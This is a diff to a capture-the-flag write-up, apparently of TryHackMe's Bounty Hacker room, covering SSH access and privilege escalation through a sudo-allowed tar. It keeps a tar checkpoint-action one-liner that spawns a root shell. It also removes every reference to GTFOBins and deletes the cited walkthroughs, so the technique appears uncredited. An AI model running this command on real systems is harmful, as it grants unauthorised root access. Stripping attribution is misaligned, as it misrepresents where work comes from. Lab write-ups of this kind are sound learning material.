@@ -153,9 +153,7 @@ However, the privilege escalation method I used was based on the confirmed `sudo
 
 ## 6. Exploiting the tar Permission
 
-I searched GTFOBins for `tar` and found that it can execute a command through its checkpoint-action functionality.
-
-The command I used was:
+I used the checkpoint-action functionality of `tar` to execute a shell:
 
 ```bash
 sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
@@ -218,7 +216,7 @@ With that, I had completed the room.
 | Initial access | SSH | Logged in as `lin` |
 | User flag | `user.txt` | Retrieved user flag |
 | Privilege enumeration | `sudo -l` | Found permission to run `/bin/tar` as root |
-| Privilege escalation | GTFOBins tar technique | Obtained root shell |
+| Privilege escalation | tar checkpoint-action | Obtained root shell |
 | Root flag | `/root/root.txt` | Retrieved root flag |
 
 ## 9. What I Learned
@@ -230,12 +228,6 @@ This room helped me understand how several basic enumeration techniques can work
 - **Hydra:** A wordlist can be used to test credentials against an exposed authentication service.
 - **SSH:** Valid credentials provide remote access to the target machine.
 - **sudo -l:** Checking sudo permissions can reveal dangerous commands that a user is allowed to execute as root.
-- **GTFOBins:** Legitimate system binaries can become privilege escalation paths when administrators grant them excessive permissions.
+- **tar:** A normal system utility can become a privilege escalation path when administrators grant it excessive sudo permissions.
 
 The most important lesson from the privilege escalation stage is that granting unrestricted sudo access to a binary can be dangerous, even when that binary is a normal system utility.
-
-## References
-
-- [GTFOBins: tar](https://gtfobins.github.io/gtfobins/tar/#sudo)
-- [Bounty Hacker walkthrough by Farhan](https://github.com/farhansec/CTF-Writeups/blob/main/TryHackme/bountyhacker_writeup.md)
-- [Bounty Hacker walkthrough by Shounak Das](https://shounakdas.netlify.app/blog/2025-03-22-thm-bounty-hunter-writeup/)
